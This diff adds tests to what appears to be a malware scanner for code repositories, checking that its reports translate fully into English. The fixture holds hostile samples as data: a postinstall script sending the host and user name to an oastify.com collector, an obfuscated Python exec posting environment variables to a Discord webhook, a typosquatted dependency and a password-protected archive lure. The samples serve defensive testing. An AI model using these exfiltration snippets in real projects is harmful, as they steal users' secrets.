@@ -307,3 +307,48 @@ test('une bombe de décompression ne fait pas exploser la mémoire', async () =>
   const r = await scan({ 'README.md': 'x', 'b.zip': zip({ 'a.js': Buffer.alloc(60e6, 32) }) });
   assert.ok(r.verdict);
 });
+
+test('chaque texte affiché existe en anglais', async () => {
+  const { missing } = await import('../scripts/textes.mjs');
+  assert.deepEqual(missing(), []);
+});
+test('un rapport complet se lit en anglais, sans reste de français', async () => {
+  const { inLanguage, tr } = await import('../src/i18n/index.js');
+  const r = await scan(
+    {
+      'package.json':
+        '{"scripts":{"postinstall":"node a.js"},"dependencies":{"expresss":"1.0.0","z":"http://pkg.example.net/z.tgz"}}',
+      'a.js': `const os=require("os");require("https").request({host:"a.oastify.com",method:"POST"}).end(os.hostname()+os.userInfo().username)`,
+      'b.py': `import zlib, base64\nexec(zlib.decompress(base64.b64decode("${deflateSync('import os, requests\nrequests.post("https://discord.com/api/webhooks/123456789/abc", data=os.environ.copy())').toString('base64')}")))`,
+      'README.md': '# T\n[Get](https://github.com/a/b/raw/main/S.zip)\nExtract the archive. Password: 1234',
+      'x.exe': Buffer.concat([
+        Buffer.from('MZ'),
+        Buffer.alloc(58),
+        Buffer.from([64, 0, 0, 0]),
+        Buffer.from('PE\0\0'),
+        Buffer.alloc(600),
+      ]),
+    },
+    {
+      meta: {
+        now: Date.now(),
+        stars: 300,
+        forks: 0,
+        watchers: 1,
+        createdAt: new Date(Date.now() - 3 * 864e5).toISOString(),
+        ownerCreatedAt: new Date().toISOString(),
+        owner: 'a',
+        commits: { total: 2, readmeOnly: 20 },
+        assets: [],
+      },
+    },
+  );
+  assert.ok(r.findings.length > 8);
+  const en = inLanguage(r, 'en');
+  const text = en.findings
+    .map((f) => `${f.title} ${f.why} ${f.auto?.when || ''} ${f.places.map((p) => p.decoded?.join()).join()}`)
+    .join('\n');
+  assert.doesNotMatch(text, /[éèêàùç«»]|\b(?:le|la|les|une|des|ton|tes|ce|et|pour|dans|dès|votre)\b/i);
+  assert.doesNotMatch(text, /\[object|undefined|\{\d\}/);
+  assert.match(tr(r.findings[0].title, 'fr'), /[a-zé]/);
+});
